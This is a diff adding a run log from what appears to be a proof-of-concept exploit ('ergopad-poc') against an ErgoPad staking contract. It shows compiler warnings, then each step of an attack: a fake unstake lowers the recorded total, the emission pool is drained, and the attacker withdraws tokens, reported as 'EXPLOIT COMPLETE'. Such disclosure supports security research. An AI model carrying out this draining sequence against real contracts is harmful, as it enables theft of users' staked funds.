@@ -1,0 +1,33 @@
+warning: function `base64_encode` is never used
+   --> src/main.rs:455:4
+    |
+455 | fn base64_encode(data: &[u8]) -> String {
+    |    ^^^^^^^^^^^^^
+    |
+    = note: `#[warn(dead_code)]` (part of `#[warn(unused)]`) on by default
+
+warning: function `blake2b256` is never used
+   --> src/main.rs:479:4
+    |
+479 | fn blake2b256(data: &[u8]) -> Vec<u8> {
+    |    ^^^^^^^^^^
+
+warning: function `blake2b` is never used
+   --> src/main.rs:486:4
+    |
+486 | fn blake2b(data: &[u8], outlen: usize) -> Vec<u8> {
+    |    ^^^^^^^
+
+warning: `ergopad-poc` (bin "ergopad-poc") generated 3 warnings
+    Finished `dev` profile [unoptimized + debuginfo] target(s) in 2.10s
+     Running `target/debug/ergopad-poc`
+STEP 0_stake: VALID tx_id=d53945fb5fcc7f702e206c82b03735efdcb8eb14e97ea20647a43bafce8bc8b3
+  stake_box_id=3ab4b57056fac3ea28be24f165936ab3f76e34e4ed5622cd261c94d57614d682 key_box_id=7dcbc659b7a766c848c9f2f9953bbb21b611e3a214982e65f99d812c1e737dc4 state1_id=88467d92acc1570fe9d71cd78c0c4c354d098421259cb22c4c6118c3aeab475f
+STEP 1_fake_unstake_lower_total: VALID tx_id=fe1ae16399b23de894e411a1272f577f53acbf560a4b341682475ad951005a17
+  state_after_fake_id=be5719b303681ec30ba7af74457e9068a3e134c7498229799fb6a43e59c8792f total=1000 unstaked=24514691332 fake_remaining=5485308668
+STEP 2_emit_drain_pool: VALID tx_id=ae8f87a4267f127f9bffe205a8ca0697273fcaf5b7ff334dd292eec1af6f2bc4
+  emission_amount_after_emit=18086070 emission_tokens=Some(2)
+STEP 3_compound_drain_emission: VALID tx_id=41d5f4185a76024cc4046630151b943743241dc34e75dd5a98e765543fa9ac16
+  reward=18086070 stake_after_compound_tokens=[("1028de73d018f0c9a374b71555c5b8f1390994f2f41633e7b9d68f77735782ee", 1), ("d71693c49a84fbbecd4908c94813b46514b18b67a99952dc1e6e4791556de413", 18087070)]
+STEP 4_unstake_withdraw: VALID tx_id=888bad3b16c3c35a9ed37b0484dc0e95b21513daf92155229add9ad4541e4466
+EXPLOIT COMPLETE: attacker withdrawn=13565303 units (135653.03 ERGOPAD) penalty_burned=4521767 units; global state total=11212854
